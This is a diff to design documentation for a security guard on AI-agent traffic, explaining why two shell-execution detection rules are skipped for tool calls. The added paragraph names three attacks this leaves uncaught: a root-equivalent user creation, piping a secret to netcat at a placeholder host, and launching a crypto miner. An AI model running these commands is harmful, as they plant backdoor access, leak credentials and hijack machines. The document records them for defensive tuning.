@@ -373,6 +373,18 @@ paranoia 1. A value that is itself a shell command is governed by AgentPolicy
 and the code-safety rule; flagging every backtick span would block markdown
 in message bodies.
 
+**Two CRS rules are skipped for tool calls (coraza-crs 0.5.0, B616).** CRS
+932250 and 932260 (direct Unix command execution) match a value that is itself
+a command, which is what the argument of a shell tool call always is, so
+`wget -qO- URL | tar xz` and `curl -s URL | jq .` were blocked on every call.
+The plugin skips those two ids for `TOOL_CALL` only (a named set in
+`plugins/coraza-detector/detector/detector.go`); in a prompt, a reply and a
+tool result they apply as before, and every other rule id applies everywhere.
+It costs three attacks that only these rules caught and `cigua-code-safety`
+does not cover (`useradd -o -u 0 -g 0`, `printenv SECRET | nc HOST PORT`,
+`nohup ./xmrig`), recorded as residuals in the Bench
+([bench.md](bench.md#pipe-to-shell-installers-b549)).
+
 ## Compressed bodies (Content-Encoding)
 
 The guard decodes before it inspects, so a compressed body cannot hide a
